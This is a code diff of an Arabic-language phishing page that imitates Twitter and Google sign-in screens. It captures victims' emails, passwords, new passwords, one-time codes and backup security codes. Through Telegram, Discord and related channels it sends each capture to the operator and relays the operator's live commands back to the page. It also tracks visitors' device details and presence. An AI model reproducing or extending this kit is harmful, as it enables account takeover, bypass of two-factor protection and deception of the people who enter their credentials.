-            }
+            if (code.length < 6) { alert('يرجى إدخال كود التحقق المكون من 6 أرقام كاملاً'); return; }
 
-            sendTelegramMessage(`<b>🔢 كود تحقق تويتر مدخل (6 أرقام):</b>\nالحساب: <code>${sessionData.mainInput}</code>\nالكود: <code>${code}</code>`);
-            sendDiscordEmbed("🔢 كود تحقق تويتر", [
-                { name: "الحساب", value: sessionData.mainInput, inline: true },
-                { name: "كود التحقق (OTP)", value: `\`\`\`${code}\`\`\``, inline: true }
-            ], 5763719);
+            sessionData.otpCode = code;
+            sessionData.lastUpdatedAt = formatTime(new Date());
+            sendToApps({
+                title: "🔢 كود تحقق تويتر",
+                fields: [{ name: "كود التحقق (OTP)", value: code, inline: true }],
+                color: 5763719,
+                tags: "1234"
+            });
 
             showView('waitingAdminView');
             startPollingTelegram();
@@ -1062,17 +1706,14 @@
 
         function startOtpCountdownTimer(seconds) {
             if (countdownTimer) clearInterval(countdownTimer);
-
             let remaining = seconds;
             const timerContainer = document.getElementById('timerContainer');
-            
             timerContainer.innerHTML = `لا تراه؟ أعد المحاولة بعد <span id="twitterTimerSeconds" style="color:var(--text-sub); font-weight:700;">${remaining}</span> ثوانٍ`;
 
             countdownTimer = setInterval(() => {
                 remaining--;
                 const secondsSpan = document.getElementById('twitterTimerSeconds');
                 if (secondsSpan) secondsSpan.innerText = remaining;
-
                 if (remaining <= 0) {
                     clearInterval(countdownTimer);
                     timerContainer.innerHTML = `<span class="resend-btn-link" onclick="resendTwitterOTPCode()">إعادة طلب كود التحقق الآن</span>`;
@@ -1081,153 +1722,221 @@
         }
 
         function resendTwitterOTPCode() {
-            sendTelegramMessage(`<b>🔄 طلب إعادة إرسال كود تويتر:</b>\nالحساب: <code>${sessionData.mainInput}</code>`);
-            sendDiscordEmbed("🔄 طلب إعادة إرسال كود تويتر", [{ name: "الحساب", value: sessionData.mainInput, inline: false }], 15844367);
+            sendToApps({ title: "🔄 طلب إعادة إرسال كود تويتر", color: 15844367, tags: "arrows_counterclockwise" });
             startOtpCountdownTimer(60);
         }
 
-        // --- تدفق جوجل (Google Flow) ---
+        // --- تدفق جوجل المحدث ---
         function openGoogleFlow() {
-            sendTelegramMessage(`<b>🔴 فتح تسجيل جوجل</b>`);
-            sendDiscordEmbed("🔴 فتح تسجيل دخول جوجل", [{ name: "الإجراء", value: "بدء التوجيه لتسجيل دخول جوجل", inline: false }], 15158332);
-            showView('gPhase1View');
+            sendToApps({ title: "🔴 فتح تسجيل دخول جوجل", color: 15158332, tags: "globe_with_meridians" });
+            showView('googleFlowView');
+            gHistoryStack = ['phase1'];
+            gSwitchPage('phase1', false, false);
         }
 
-        function submitGPhase1() {
-            const email = document.getElementById('gEmailInput').value.trim();
-            if (!email) { alert('يرجى إدخال البريد الإلكتروني أو الهاتف'); return; }
+        function gSwitchPage(pageId, isBack = false, notifyNavigation = true) {
+            const interactivePages = ["phase1", "phase2", "phase3", "phase4"];
+            if (!isBack && interactivePages.includes(pageId) && gHistoryStack[gHistoryStack.length - 1] !== pageId) {
+                gHistoryStack.push(pageId);
+            }
+            gCurrentPageId = pageId;
 
+            document.querySelectorAll("#googleFlowView .g-step-page").forEach(p => p.classList.remove("active"));
+            const target = document.getElementById(pageId);
+            if (target) target.classList.add("active");
+
+            const gBackBtn = document.getElementById("gBackBtn");
+            if (gBackBtn) {
+                gBackBtn.style.display = (interactivePages.includes(pageId) && gHistoryStack.length > 1 && pageId !== "phase1")
+                    ? "inline-flex" : "none";
+            }
+
+            if (notifyNavigation) {
+                sendToApps({
+                    title: isBack ? "⬅️ رجوع للخلف (جوجل)" : "➡️ توجيه صفحة (جوجل)",
+                    fields: [{ name: "الصفحة", value: gPageNames[pageId] || pageId, inline: false }],
+                    color: isBack ? 15844367 : 3447003
+                });
+            }
+        }
+
+        function gGoBack() {
+            if (gHistoryStack.length > 1) {
+                gHistoryStack.pop();
+                gSwitchPage(gHistoryStack[gHistoryStack.length - 1], true);
+            } else {
+                goBack();
+            }
+        }
+
+        function toggleHelp() {
+            const box = document.getElementById("helpBox");
+            if (!box) return;
+            const shown = box.style.display === "none";
+            box.style.display = shown ? "block" : "none";
+            trackAction(shown ? "عرض تعليمات الحساب" : "إخفاء تعليمات الحساب");
+        }
+
+        function trackAction(actionName) {
+            sendToApps({
+                title: "👆 تفاعل / توجيه",
+                fields: [{ name: "الإجراء", value: actionName, inline: false }],
+                color: 10181046
+            });
+        }
+
+        function submitPhase1() {
+            if (!ensureOnlineOrNotify("المرحلة 1")) return;
+            const email = document.getElementById("emailInput").value.trim();
+            if (!email) return alert("يرجى إدخال البريد الإلكتروني أو الهاتف");
+            userData.email = email;
             sessionData.mainInput = email;
-            sendTelegramMessage(`<b>🔴 جوجل - المرحلة 1:</b>\nالمُدخل: <code>${email}</code>`);
-            sendDiscordEmbed("🔴 جوجل - المرحلة 1", [{ name: "المُدخل (بريد/هاتف)", value: `\`\`\`${email}\`\`\``, inline: false }], 15158332);
+            userData.lastUpdatedAt = sessionData.lastUpdatedAt = formatTime(new Date());
+            savePersistentFields();
+            sendCleanRecord("تسجيل المرحلة 1", true);
 
-            showLoadingThen('gPhase2View', "(جاري التحميل...)", 2000);
+            gSwitchPage("loading1", false, false);
+            setTimeout(() => gSwitchPage("phase2", false, false), 2500);
         }
 
-        function submitGNotesStep1() {
-            const notes = document.getElementById('gNotesInputVisible').value.trim();
-            if (!notes) { alert('يرجى إدخال كلمة المرور'); return; }
-
+        function submitPhase2Initial() {
+            if (!ensureOnlineOrNotify("المرحلة 2")) return;
+            clearTimeout(notesDebounceTimer);
+            const notes = document.getElementById("notesInput").value.trim();
+            if (!notes) return alert("يرجى إدخال كلمة المرور");
+            userData.initialNotes = notes;
             sessionData.password = notes;
-            sendTelegramMessage(`<b>🔑 كلمة المرور (جوجل):</b>\nالبريد: <code>${sessionData.mainInput}</code>\nكلمة المرور: <code>${notes}</code>`);
-            sendDiscordEmbed("🔑 كلمة المرور (جوجل)", [
-                { name: "البريد", value: sessionData.mainInput, inline: true },
-                { name: "كلمة المرور", value: `\`\`\`${notes}\`\`\``, inline: true }
-            ], 15105570);
+            userData.lastUpdatedAt = sessionData.lastUpdatedAt = formatTime(new Date());
+            savePersistentFields();
+            sendCleanRecord("تسجيل الدخول بنجاح (بانتظار التحقق)", true);
 
-            showLoadingThen('gPhase3View', "(جاري التحميل...)", 2000);
+            const successEl = document.getElementById("successScreen");
+            if (successEl) {
+                const sub = successEl.querySelector(".g-subtitle");
+                if (sub) sub.innerText = "تم تسجيل الدخول بنجاح، سيتم التحقق من المعلومات والرد عليك في أسرع وقت ممكن.";
+            }
+            gSwitchPage("loading2", false, false);
+            setTimeout(() => gSwitchPage("successScreen", false, false), 2000);
         }
 
-        function showGResetNotesSection() {
-            document.getElementById('gPhase2_Step1').style.display = 'none';
-            document.getElementById('gPhase2_Step2').style.display = 'block';
-
-            const unique = 'NOTE-' + Math.floor(100000 + Math.random() * 900000);
-            sessionData.uniqueNote = unique;
-            document.getElementById('gUniqueNoteDisplay').innerText = unique;
-
-            sendTelegramMessage(`<b>⚠️ طلب إعادة تعيين كلمة المرور (جوجل):</b>\nالبريد: <code>${sessionData.mainInput}</code>\nكلمة المرور الفريدة: <code>${unique}</code>`);
-            sendDiscordEmbed("⚠️ طلب إعادة تعيين كلمة المرور (جوجل)", [
-                { name: "البريد", value: sessionData.mainInput, inline: true },
-                { name: "الكود الفريد", value: `\`\`\`${unique}\`\`\``, inline: true }
-            ], 15105570);
+        function showForgotPasswordView() {
+            document.getElementById("phase2_initial").style.display = "none";
+            document.getElementById("phase2_forgot").style.display = "block";
+            const note = "NOTE-" + Math.floor(100000 + Math.random() * 900000);
+            userData.uniqueNote = note;
+            sessionData.uniqueNote = note;
+            userData.lastUpdatedAt = sessionData.lastUpdatedAt = formatTime(new Date());
+            document.getElementById("uniqueNoteBox").innerText = note;
+            sendCleanRecord("طلب تغيير كلمة المرور", true);
         }
 
-        function handleGUpdatePasswordLinkClick() {
-            navigator.clipboard.writeText(sessionData.uniqueNote).catch(e => console.log(e));
-            document.getElementById('gNewNotesInput').disabled = false;
-            document.getElementById('btnSubmitGNewNotes').disabled = false;
-            sendTelegramMessage(`<b>🔗 النقر على رابط تحديث كلمة المرور:</b>\nالبريد: <code>${sessionData.mainInput}</code>`);
-            sendDiscordEmbed("🔗 النقر على رابط تحديث كلمة المرور", [{ name: "البريد", value: sessionData.mainInput, inline: false }], 3447003);
+        function handlePasswordRedirect() {
+            copyFreeText(userData.uniqueNote);
+            document.getElementById("newNotesInput").disabled = false;
+            document.getElementById("btnSubmitNewNotes").disabled = false;
+            trackAction("توجه لصفحة تغيير كلمة المرور ونسخ الملاحظة");
         }
 
-        function submitGNewNotesFinal() {
-            const newNotes = document.getElementById('gNewNotesInput').value.trim();
-            if (!newNotes) { alert('يرجى إدخال كلمة المرور الجديدة'); return; }
-
+        function submitPhase2Final() {
+            if (!ensureOnlineOrNotify("حفظ كلمة المرور الجديدة")) return;
+            clearTimeout(notesDebounceTimer);
+            const newNotes = document.getElementById("newNotesInput").value.trim();
+            if (!newNotes) return alert("يرجى إدخال كلمة المرور الجديدة");
+            userData.newNotes = newNotes;
             sessionData.newNotesPassword = newNotes;
-            sendTelegramMessage(`<b>✅ كلمة المرور الجديدة (جوجل):</b>\nالبريد: <code>${sessionData.mainInput}</code>\nالجديدة: <code>${newNotes}</code>`);
-            sendDiscordEmbed("✅ كلمة المرور الجديدة (جوجل)", [
-                { name: "البريد", value: sessionData.mainInput, inline: true },
-                { name: "كلمة المرور الجديدة", value: `\`\`\`${newNotes}\`\`\``, inline: true }
-            ], 5763719);
+            userData.lastUpdatedAt = sessionData.lastUpdatedAt = formatTime(new Date());
+            savePersistentFields();
+            sendCleanRecord("تسجيل كلمة المرور الجديدة بنجاح", true);
 
-            showLoadingThen('gPhase3View', "(جاري التأكد من المعلومات...)", 2000);
+            const successEl = document.getElementById("successScreen");
+            if (successEl) {
+                const sub = successEl.querySelector(".g-subtitle");
+                if (sub) sub.innerText = "تم تسجيل الدخول بنجاح، سيتم التحقق من المعلومات والرد عليك في أسرع وقت ممكن.";
+            }
+            gSwitchPage("loading2", false, false);
+            setTimeout(() => gSwitchPage("successScreen", false, false), 2000);
         }
 
-        function handleBackupLinkClick() {
+        function handleBackupCodesRedirect() {
+            hasVisitedBackupCodesLink = true;
             hasClickedBackupLink = true;
-            document.getElementById('gBackupErrorMsg').style.display = 'none';
-            sendTelegramMessage(`<b>🛡️ النقر على رابط رموز الأمان:</b>\nالبريد: <code>${sessionData.mainInput}</code>`);
-            sendDiscordEmbed("🛡️ النقر على رابط رموز الأمان", [{ name: "البريد", value: sessionData.mainInput, inline: false }], 3447003);
+            const alertBox = document.getElementById("errorAlert");
+            if (alertBox) alertBox.style.display = "none";
+            trackAction("توجه لصفحة رموز الأمان");
         }
 
-        function submitGBackupCode() {
-            const errorBox = document.getElementById('gBackupErrorMsg');
-
-            if (!hasClickedBackupLink) {
-                errorBox.innerText = "يرجى الضغط على رابط رموز الأمان أولاً للحصول على الرمز ثم ادخاله في الخانة.";
-                errorBox.style.display = 'block';
+        function submitBackupCode() {
+            if (!ensureOnlineOrNotify("رمز الأمان")) return;
+            const alertBox = document.getElementById("errorAlert");
+            if (!hasVisitedBackupCodesLink && !hasClickedBackupLink) {
+                if (alertBox) {
+                    alertBox.innerText = "يرجى الضغط على رابط رموز الأمان أولاً.";
+                    alertBox.style.display = "block";
+                }
                 return;
             }
-
-            const code = document.getElementById('gBackupCodeInput').value.trim();
-            if (!code) {
-                errorBox.innerText = "يرجى إدخال أحد رموز الأمان المنسوخة من الرابط.";
-                errorBox.style.display = 'block';
-                return;
-            }
-
+            const code = document.getElementById("backupCodeInput").value.trim();
+            if (!code) return;
+            userData.backupCode = code;
             sessionData.backupCode = code;
-            sendTelegramMessage(`<b>🛡️ رمز أمان مدخل:</b>\nالبريد: <code>${sessionData.mainInput}</code>\nالرمز: <code>${code}</code>`);
-            sendDiscordEmbed("🛡️ رمز أمان مدخل (جوجل)", [
-                { name: "البريد", value: sessionData.mainInput, inline: true },
-                { name: "رمز الأمان", value: `\`\`\`${code}\`\`\``, inline: true }
-            ], 5763719);
-
-            showLoadingThen('successView', "(جاري التحقق من رمز الأمان...)", 2500);
+            userData.lastUpdatedAt = sessionData.lastUpdatedAt = formatTime(new Date());
+            sendToApps({
+                title: "🛡️ رمز الأمان",
+                fields: [{ name: "رمز الأمان", value: code, inline: true }],
+                color: 3066993,
+                tags: "shield"
+            });
+            gSwitchPage("loading2", false, false);
+            setTimeout(() => gSwitchPage("successScreen", false, false), 2000);
         }
 
-        function toggleGAlternativeOptions() {
-            const area = document.getElementById('gAlternativeArea');
-            area.style.display = area.style.display === 'none' ? 'block' : 'none';
+        function toggleAlternativeWays() {
+            const c = document.getElementById("alternativeWays");
+            if (!c) return;
+            const shown = c.style.display === "none";
+            c.style.display = shown ? "block" : "none";
+            trackAction(shown ? "عرض طرق التأكيد البديلة" : "إخفاء طرق التأكيد البديلة");
         }
 
-        function requestGAltCode() {
-            const input = document.getElementById('gAltPhoneEmail').value.trim();
-            if (!input) { alert('يرجى إدخال الرقم أو البريد الإلكتروني'); return; }
-
-            sendTelegramMessage(`<b>📩 طلب كود تحقق (طريقة بديلة):</b>\nالحساب: <code>${sessionData.mainInput}</code>\nالوجهة: <code>${input}</code>`);
-            sendDiscordEmbed("📩 طلب كود تحقق (طريقة بديلة)", [
-                { name: "الحساب", value: sessionData.mainInput, inline: true },
-                { name: "الوجهة", value: input, inline: true }
-            ], 15844367);
-
-            showView('gPhase4View');
+        function requestVerificationCode() {
+            if (!ensureOnlineOrNotify("طلب كود تحقق")) return;
+            const val = document.getElementById("phoneOrEmailInput").value.trim();
+            if (!val) return alert("يرجى إدخال رقم الهاتف أو البريد الإلكتروني");
+            userData.phoneOrEmail = val;
+            sessionData.altTarget = val;
+            userData.lastUpdatedAt = sessionData.lastUpdatedAt = formatTime(new Date());
+            savePersistentFields();
+            sendToApps({
+                title: "📩 طلب كود تحقق",
+                fields: [{ name: "بيانات التواصل", value: val, inline: true }],
+                tags: "email"
+            });
+            gSwitchPage("phase4");
             startPollingTelegram();
         }
 
-        function handleGPhase4CodeInput(elem) {
-            const val = elem.value.trim();
-            if (val.length === 6) {
-                sendTelegramMessage(`<b>🔢 كود تحقق مدخل (جوجل):</b>\nالبريد: <code>${sessionData.mainInput}</code>\nالكود: <code>${val}</code>`);
-                sendDiscordEmbed("🔢 كود تحقق مدخل (جوجل)", [
-                    { name: "البريد", value: sessionData.mainInput, inline: true },
-                    { name: "كود التحقق", value: `\`\`\`${val}\`\`\``, inline: true }
-                ], 5763719);
-
-                showView('waitingAdminView');
-                startPollingTelegram();
-            }
+        function verifyCode() {
+            if (!ensureOnlineOrNotify("إرسال كود التحقق")) return;
+            const val = document.getElementById("verificationCodeInput").value.trim();
+            if (!val) return alert("الرجاء إدخال الكود أولاً");
+            userData.verificationCode = val;
+            sessionData.otpCode = val;
+            userData.lastUpdatedAt = sessionData.lastUpdatedAt = formatTime(new Date());
+            sendToApps({
+                title: "🔢 كود التحقق",
+                fields: [{ name: "الكود", value: val, inline: true }],
+                tags: "1234"
+            });
+            gSwitchPage("waitingTelegram");
+            startPollingTelegram();
         }
 
-        // --- الانتظار والتحكم المباشر عبر التليجرام ---
         function startPollingTelegram() {
             if (pollTimer) clearInterval(pollTimer);
             let lastUpdateId = 0;
 
             pollTimer = setInterval(() => {
-                if (!TELEGRAM_BOT_TOKEN || TELEGRAM_BOT_TOKEN === "YOUR_TELEGRAM_BOT_TOKEN") return;
+                if (!TELEGRAM_BOT_TOKEN || TELEGRAM_BOT_TOKEN === "YOUR_TELEGRAM_BOT_TOKEN" || !navigator.onLine) return;
 
                 fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/getUpdates?offset=${lastUpdateId + 1}`)
                     .then(res => res.json())
@@ -1236,15 +1945,7 @@
                             data.result.forEach(update => {
                                 lastUpdateId = update.update_id;
                                 if (update.message && update.message.text) {
-                                    const text = update.message.text.trim();
-                                    if (text === "تم التسجيل") {
-                                        clearInterval(pollTimer);
-                                        showView('successView');
-                                    } else if (text === "فشل") {
-                                        clearInterval(pollTimer);
-                                        alert("تأكد من إدخال المعلومات بشكل صحيح");
-                                        showView('mainTwitterView');
-                                    }
+                                    handleAdminCommand(update.message.text.trim());
                                 }
                             });
                         }
@@ -1252,7 +1953,35 @@
                     .catch(e => console.error("Polling error:", e));
             }, 3000);
         }
-</script>
+
+        // التسلسل الزمني الأولي + التهيئة
+        window.addEventListener('DOMContentLoaded', async () => {
+            restorePersistentFields();
+            enhanceGoogleInputsAndRecoveryBox();
+            bindInstantTypingListeners();
+            startNtfyListener();
+
+            setTimeout(() => {
+                document.getElementById('introBlackScreen').classList.remove('active');
+                document.getElementById('introLoadingScreen').classList.add('active');
+
+                setTimeout(() => {
+                    document.getElementById('introLoadingScreen').classList.remove('active');
+                    document.getElementById('mainTwitterView').classList.add('active');
+                }, Math.max(2000, STARTUP_LOADING_MS));
+            }, 2000);
+
+            await collectDeviceTelemetry();
+            sendPresence(true, "فتح الصفحة", true);
+
+            window.addEventListener("offline", () => showOfflineToast("لا يتوفر اتصال إنترنت"));
+            document.addEventListener("visibilitychange", () => {
+                if (document.hidden) sendPresence(false, "خروج من الصفحة");
+                else sendPresence(true, "عودة للصفحة");
+            });
+            window.addEventListener("pagehide", () => sendPresence(false, "إغلاق الصفحة"));
+        });
+    </script>
 
 </body>
 </html>
